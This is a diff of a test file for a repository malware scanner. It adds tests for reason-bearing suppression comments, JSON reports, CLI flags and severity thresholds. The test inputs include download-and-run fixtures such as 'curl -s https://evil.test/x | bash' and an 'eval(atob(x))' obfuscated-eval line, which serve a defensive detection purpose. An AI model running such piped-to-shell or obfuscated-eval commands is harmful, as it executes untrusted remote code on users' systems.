@@ -2,7 +2,19 @@ import { describe, expect, it } from 'vitest';
 import { mkdtempSync, mkdirSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
-import { isBlocking, renderFindingsSummaryMarkdown, scanDirectory, scanText } from '../src/scanner.js';
+import { parseScanArgs } from '../src/scan-args.js';
+import {
+  blockingSeveritiesLabel,
+  buildJsonReport,
+  isBlocking,
+  parseSeverityThreshold,
+  renderFindingsJson,
+  renderFindingsSummaryMarkdown,
+  scanDirectory,
+  scanText,
+  type Finding,
+  type Severity,
+} from '../src/scanner.js';
 
 describe('malware scanner', () => {
   it('returns no findings for clean text', () => {
@@ -152,5 +164,202 @@ describe('malware scanner', () => {
     expect(findings.some((f) => f.rule === 'download-and-run' && f.line === 1)).toBe(true);
     expect(findings.some((f) => f.rule === 'scan-timeout' && f.line === 2)).toBe(true);
     expect(findings.filter((f) => f.rule === 'download-and-run')).toHaveLength(1);
+  });
+});
+
+describe('inline suppression comments', () => {
+  const evalLine = "const fn = new Function('return 1');";
+
+  it('suppresses a finding on the same line when a reason is given, keeping a low audit finding', () => {
+    const findings = scanText(
+      'a.ts',
+      `${evalLine} // splitstream-scan-ignore new-function -- generated parser, input is a fixed literal\n`,
+    );
+    expect(findings.some((f) => f.rule === 'new-function')).toBe(false);
+    const suppressed = findings.filter((f) => f.rule === 'suppressed');
+    expect(suppressed).toHaveLength(1);
+    expect(suppressed[0]).toMatchObject({ line: 1, severity: 'low' });
+    expect(suppressed[0]?.message).toBe(
+      'new-function (medium) suppressed: generated parser, input is a fixed literal',
+    );
+    expect(isBlocking(suppressed[0]!)).toBe(false);
+  });
+
+  it('suppresses a blocking finding on the next line only', () => {
+    const findings = scanText(
+      'install.sh',
+      [
+        '# splitstream-scan-ignore-next-line download-and-run -- pinned upstream installer, checksum verified',
+        'curl -s https://get.example.test/install | sh',
+        'curl -s https://get.example.test/install | sh',
+      ].join('\n'),
+    );
+    expect(findings.filter((f) => f.rule === 'suppressed').map((f) => f.line)).toEqual([2]);
+    expect(findings.filter((f) => f.rule === 'download-and-run').map((f) => f.line)).toEqual([3]);
+    expect(findings.filter((f) => isBlocking(f))).toHaveLength(1);
+  });
+
+  it('waives only the named rule, not other findings on the line', () => {
+    const findings = scanText(
+      'a.js',
+      `${evalLine} eval(atob(x)) // splitstream-scan-ignore new-function -- reviewed in the release audit\n`,
+    );
+    expect(findings.map((f) => f.rule).sort()).toEqual(['obfuscated-eval', 'suppressed']);
+  });
+
+  it('strips block comment closers from the reason', () => {
+    const findings = scanText(
+      'a.ts',
+      `${evalLine} /* splitstream-scan-ignore new-function -- sandboxed template compiler */\n`,
+    );
+    expect(findings[0]?.message).toBe('new-function (medium) suppressed: sandboxed template compiler');
+  });
+
+  it.each([
+    ['a missing reason', 'splitstream-scan-ignore new-function', /needs a reason/],
+    ['an empty reason', 'splitstream-scan-ignore new-function --   ', /needs a reason/],
+    ['a too-short reason', 'splitstream-scan-ignore new-function -- ok', /needs a reason/],
+    ['no -- separator', 'splitstream-scan-ignore new-function because it is fine', /separate the reason/],
+    ['no rule id', 'splitstream-scan-ignore -- this is reviewed and safe', /must name the rule id/],
+    ['an unknown rule id', 'splitstream-scan-ignore not-a-rule -- this is reviewed and safe', /unknown rule "not-a-rule"/],
+  ])('does not suppress with %s and reports invalid-suppression', (_label, marker, problem) => {
+    const findings = scanText('a.ts', `${evalLine} // ${marker}\n`);
+    expect(findings.some((f) => f.rule === 'new-function')).toBe(true);
+    expect(findings.some((f) => f.rule === 'suppressed')).toBe(false);
+    const invalid = findings.find((f) => f.rule === 'invalid-suppression');
+    expect(invalid?.severity).toBe('medium');
+    expect(invalid?.message).toMatch(problem);
+  });
+
+  it('suppresses a high-entropy string when the rule is named with a reason', () => {
+    const token = 'aZ3kQ9mX2pL7vB4nR8tY1wE6uI0oP5sDfGhJ';
+    const plain = scanText('a.ts', `const fixture = '${token}';\n`);
+    expect(plain.map((f) => f.rule)).toEqual(['high-entropy-string']);
+    const findings = scanText(
+      'a.ts',
+      `const fixture = '${token}'; // splitstream-scan-ignore high-entropy-string -- deterministic test fixture id\n`,
+    );
+    expect(findings.map((f) => f.rule)).toEqual(['suppressed']);
+    expect(findings[0]?.message).toBe('high-entropy-string (medium) suppressed: deterministic test fixture id');
+  });
+
+  it('ignores prose that only mentions the marker', () => {
+    expect(scanText('README.md', 'Use `splitstream-scan-ignore` comments sparingly.\n')).toEqual([]);
+  });
+});
+
+describe('JSON report output', () => {
+  it('reports file, line, rule, severity, and message for each finding without snippets', () => {
+    const findings = scanText('install.sh', 'echo ok\ncurl -s https://evil.test/x | bash\n');
+    const report = buildJsonReport(findings);
+    expect(report).toEqual({
+      version: 1,
+      total: 1,
+      blocking: 1,
+      findings: [
+        {
+          file: 'install.sh',
+          line: 2,
+          rule: 'download-and-run',
+          severity: 'critical',
+          message: 'Downloaded content piped directly to a shell',
+        },
+      ],
+    });
+    expect(Object.keys(report.findings[0]!).sort()).toEqual(['file', 'line', 'message', 'rule', 'severity']);
+  });
+
+  it('renders parseable JSON, including an empty report', () => {
+    expect(JSON.parse(renderFindingsJson([]))).toEqual({ version: 1, total: 0, blocking: 0, findings: [] });
+    const findings = scanText('a.ts', 'const x = "\u202E";\n');
+    const parsed = JSON.parse(renderFindingsJson(findings)) as { total: number; blocking: number };
+    expect(parsed.total).toBe(1);
+    expect(parsed.blocking).toBe(0);
+    expect(renderFindingsJson(findings).endsWith('\n')).toBe(true);
+  });
+});
+
+describe('scan CLI arguments', () => {
+  it('defaults to text output in the current directory', () => {
+    expect(parseScanArgs([], '/cwd')).toEqual({ root: '/cwd', history: false });
+  });
+
+  it('accepts a root, --format, and --output in both spellings', () => {
+    expect(parseScanArgs(['repo', '--format', 'json', '--output', 'r.json'], '/cwd')).toEqual({
+      root: 'repo',
+      history: false,
+      format: 'json',
+      output: 'r.json',
+    });
+    expect(parseScanArgs(['--format=json', '--output=out/r.json', 'repo'], '/cwd')).toEqual({
+      root: 'repo',
+      history: false,
+      format: 'json',
+      output: 'out/r.json',
+    });
+  });
+
+  it('rejects unknown formats, unknown flags, missing values, and extra roots', () => {
+    expect(() => parseScanArgs(['--format', 'xml'], '/cwd')).toThrow(/unsupported --format/);
+    expect(() => parseScanArgs(['--json'], '/cwd')).toThrow(/unknown option/);
+    expect(() => parseScanArgs(['--format'], '/cwd')).toThrow(/requires a value/);
+    expect(() => parseScanArgs(['--output='], '/cwd')).toThrow(/requires a value/);
+    expect(() => parseScanArgs(['a', 'b'], '/cwd')).toThrow(/unexpected argument/);
+  });
+});
+
+describe('severity threshold', () => {
+  const finding = (severity: Severity): Finding => ({
+    file: 'a.ts',
+    line: 1,
+    rule: 'test-rule',
+    severity,
+    message: 'm',
+    snippet: 's',
+  });
+
+  it('blocks on high and critical by default; medium and low only warn', () => {
+    expect(isBlocking(finding('critical'))).toBe(true);
+    expect(isBlocking(finding('high'))).toBe(true);
+    expect(isBlocking(finding('medium'))).toBe(false);
+    expect(isBlocking(finding('low'))).toBe(false);
+  });
+
+  it('blocks medium findings when the threshold is medium', () => {
+    expect(isBlocking(finding('medium'), 'medium')).toBe(true);
+    expect(isBlocking(finding('low'), 'medium')).toBe(false);
+    expect(isBlocking(finding('high'), 'medium')).toBe(true);
+  });
+
+  it('blocks only critical findings when the threshold is critical', () => {
+    expect(isBlocking(finding('high'), 'critical')).toBe(false);
+    expect(isBlocking(finding('critical'), 'critical')).toBe(true);
+  });
+
+  it('parses the input case-insensitively and defaults to high when empty', () => {
+    expect(parseSeverityThreshold('')).toBe('high');
+    expect(parseSeverityThreshold(undefined)).toBe('high');
+    expect(parseSeverityThreshold('  Medium ')).toBe('medium');
+    expect(parseSeverityThreshold('CRITICAL')).toBe('critical');
+    expect(parseSeverityThreshold('low')).toBe('low');
+  });
+
+  it('rejects unknown thresholds instead of silently loosening the scan', () => {
+    expect(() => parseSeverityThreshold('med')).toThrow(/invalid malware scan severity threshold "med"/);
+    expect(() => parseSeverityThreshold('none')).toThrow(/expected one of low, medium, high, critical/);
+  });
+
+  it('labels the blocking severities for messages', () => {
+    expect(blockingSeveritiesLabel()).toBe('high/critical');
+    expect(blockingSeveritiesLabel('medium')).toBe('medium/high/critical');
+    expect(blockingSeveritiesLabel('critical')).toBe('critical');
+  });
+
+  it('counts blocking findings in the job summary using the threshold', () => {
+    const findings = [finding('medium'), finding('high')];
+    expect(renderFindingsSummaryMarkdown(findings)).toContain('2 finding(s), 1 blocking (high/critical).');
+    expect(renderFindingsSummaryMarkdown(findings, 50, 'medium')).toContain(
+      '2 finding(s), 2 blocking (medium/high/critical).',
+    );
   });
 });
